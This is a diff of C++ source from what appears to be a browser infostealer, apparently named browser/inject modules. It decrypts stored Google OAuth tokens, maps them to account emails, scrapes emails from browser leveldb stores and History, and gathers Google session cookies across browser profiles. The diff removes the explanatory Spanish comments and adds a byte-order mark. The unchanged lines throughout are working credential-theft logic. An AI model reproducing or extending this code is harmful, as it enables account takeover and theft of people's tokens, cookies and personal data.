@@ -1,4 +1,4 @@
-#include "browser.h"
+﻿#include "browser.h"
 #include "minidb.h"
 #include "minijson.h"
 #include "inject.h"
@@ -222,9 +222,9 @@ static void ScanRegistry(std::vector<std::pair<std::string, std::string>>& found
 }
 }
 
-// Apps Electron/no-navegador que tambien traen "Local State" y ensucian el log
-// (scan-spotify, scan-code, scan-discord, ...). Comparacion exacta en minusculas,
-// salvo discord* que cubre "discord" y "discord-token-client".
+
+
+
 static bool ScanDenied(const std::string& lowerName) {
     if (lowerName == "code" || lowerName == "code - insiders" || lowerName == "cursor"
         || lowerName == "windsurf" || lowerName == "slack" || lowerName == "spotify"
@@ -579,7 +579,7 @@ static void LoadGoogleEmailMap(const std::string& profile,
         const J* jg = JGet(e, "gaia");
         if (ja && ja->t == 4 && !ja->s.empty()) m[Clean(ja->s)] = email;
         if (jg && jg->t == 4 && !jg->s.empty()) m[Clean(jg->s)] = email;
-        // account_id numerico a veces viene como numero en JSON viejo
+
         if (ja && ja->t == 3) m[std::to_string((long long)ja->n)] = email;
         if (jg && jg->t == 3) m[std::to_string((long long)jg->n)] = email;
     }
@@ -636,8 +636,8 @@ static void ExtractGoogleTokens(const std::string& profile, const Keys& k,
     for (auto& r : rows) {
         std::string svc = (pSvc >= 0) ? Clean(CellText(r[pSvc])) : "";
         std::string acc = (pAcc >= 0) ? Clean(CellText(r[pAcc])) : "";
-        // Esquema nuevo (Chrome 2024+): sin columna account_id, el id va en
-        // service="AccountId-<gaia>". Derivarlo para mapear email.
+
+
         if (acc.empty() && svc.rfind("AccountId-", 0) == 0)
             acc = svc.substr(10);
         std::vector<uint8_t> enc = CellBlob(r[pTok]);
@@ -651,7 +651,7 @@ static void ExtractGoogleTokens(const std::string& profile, const Keys& k,
         if (acc.empty()) acc = "-";
         auto it = emails.find(acc);
         std::string accOut = (it != emails.end()) ? (it->second + " [" + acc + "]") : acc;
-        // dedup por token (misma cuenta en varios perfiles)
+
         if (!out.empty() && out.find(tok) != std::string::npos) continue;
         out += tag + svc + " | " + accOut + " | " + tok + "\n";
         n++;
@@ -665,8 +665,8 @@ static bool IsEmailChar(char c) {
            c == '+' || c == '-';
 }
 
-// Emails en binario leveldb: gmail/googlemail directos, otros dominios solo
-// con 'google'/'gmail'/'account' a ±200 bytes (evita basura de extensiones).
+
+
 static void ScanEmailsInText(const std::string& c, const std::string& src,
                               std::map<std::string, std::string>& found,
                               bool anyDomain) {
@@ -683,7 +683,7 @@ static void ScanEmailsInText(const std::string& c, const std::string& src,
         size_t dot = dom.rfind('.');
         if (dot == std::string::npos || dom.size() - dot < 3) continue;
         if (c[a] == '.' || c[a] == '-' || c[a] == '_') continue;
-        // TLD: solo letras, 2-24 (mata "661224658.7998" y binario)
+
         std::string tld = dom.substr(dot + 1);
         if (tld.size() < 2 || tld.size() > 24) continue;
         bool tldOk = true;
@@ -700,9 +700,9 @@ static void ScanEmailsInText(const std::string& c, const std::string& src,
         if (found.count(key)) continue;
         std::string dl = Lower(dom);
         bool gmail = (dl == "gmail.com" || dl == "googlemail.com");
-        // DBs compartidas (Local/Session Storage mezclan todos los origenes):
-        // solo gmail. Los directorios IndexedDB ya van acotados por origen
-        // google (anyDomain), ahi vale cualquier dominio (Workspace propios).
+
+
+
         if (!gmail && !anyDomain) continue;
         if (found.size() >= 200) return;
         found[key] = src;
@@ -749,8 +749,8 @@ static void ScanGoogleLevelDb(const std::string& dir, const std::vector<DWORD>& 
     }
 }
 
-// Sesiones Google a nivel sitio (multi-login Gmail): emails en leveldb +
-// slots mail.google.com/mail/u/N en History + account_info de Sync.
+
+
 static void ExtractGoogleSessions(const std::string& profile, const std::string& bname,
                                    const std::vector<DWORD>& pids,
                                    std::string& out, long& nAcc) {
@@ -759,7 +759,7 @@ static void ExtractGoogleSessions(const std::string& profile, const std::string&
     ScanGoogleLevelDb(profile + "\\Local Storage\\leveldb", pids, found, "localstorage",
                        budget);
     ScanGoogleLevelDb(profile + "\\Session Storage", pids, found, "session", budget);
-    // IndexedDB de Google (mail/accounts/drive/docs): mismo formato leveldb.
+
     {
         const char* kGoogleIdb[] = {
             "https_mail.google.com",      "https_accounts.google.com",
@@ -811,7 +811,7 @@ static void ExtractGoogleSessions(const std::string& profile, const std::string&
     if (profName.empty()) profName = "Default";
     std::string tag = "[" + bname + ":" + profName + "] ";
 
-    // Sync (si existe) primero
+
     std::map<std::string, std::string> sync;
     LoadGoogleEmailMap(profile, sync);
     for (auto& kv : sync) {
@@ -826,7 +826,7 @@ static void ExtractGoogleSessions(const std::string& profile, const std::string&
         if (nAcc >= 200) break;
     }
 
-    // Slots multi-login: max N en mail.google.com/mail/u/N
+
     std::string db = profile + "\\History";
     if (HasFile(db)) {
         MiniDb d;
@@ -859,7 +859,7 @@ static void ExtractGoogleSessions(const std::string& profile, const std::string&
     }
 }
 
-// Subset de cookies ya extraidas: solo hosts google + flags de sesion.
+
 static void BuildGoogleCookies(BrowserData& it) {
     it.google_cookies.clear();
     it.google_ckflags.clear();
